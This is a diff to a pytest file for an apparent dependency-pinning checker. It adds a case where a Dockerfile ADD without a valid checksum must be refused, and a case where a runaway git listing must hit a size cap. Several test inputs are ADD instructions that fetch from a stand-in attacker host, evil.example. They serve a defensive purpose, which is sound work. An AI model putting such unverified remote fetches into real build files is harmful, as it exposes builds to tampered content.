@@ -310,6 +310,7 @@ UNCHECKED_ADD = "ADD needs a literal sha256 --checksum unless every argument is 
         "ADD $URL /x",
         f"ADD {DIGEST_OPTION}=$SUM https://evil.example/x /x",
         f"ADD {DIGEST_OPTION}=sha256:abc https://evil.example/x /x",
+        f"ADD -- {DIGEST_OPTION}=sha256:{NODE} https://evil.example/x /b/",
     ],
 )
 def test_a_dockerfile_add_of_a_remote_source_without_a_checksum_is_refused(instruction):
@@ -2867,6 +2868,14 @@ TREE_ENTRY = f"100644 blob {'0' * 40} 1\ttests/"
 @pytest.mark.parametrize("command", LISTINGS)
 def test_a_git_path_listing_over_the_record_cap_fails_the_check(command, repository, tmp_path, monkeypatch):
     fake_git(tmp_path, monkeypatch, f"printf '{TREE_ENTRY}%05000d\\0' 0; exit 0", command)
+    with pytest.raises(subprocess.SubprocessError, match=f"git {command} printed a record over the 4224 byte limit"):
+        LISTINGS[command](repository)
+
+
+@pytest.mark.parametrize("command", LISTINGS)
+def test_a_git_path_listing_whose_record_never_ends_fails_at_the_record_cap(command, repository, tmp_path, monkeypatch):
+    fake_git(tmp_path, monkeypatch, f"printf '{TREE_ENTRY}'; exec tr '\\0' a </dev/zero", command)
+    monkeypatch.setattr(verify_pins, "call_timeout", lambda deadline: 20)
     with pytest.raises(subprocess.SubprocessError, match=f"git {command} printed a record over the 4224 byte limit"):
         LISTINGS[command](repository)
 
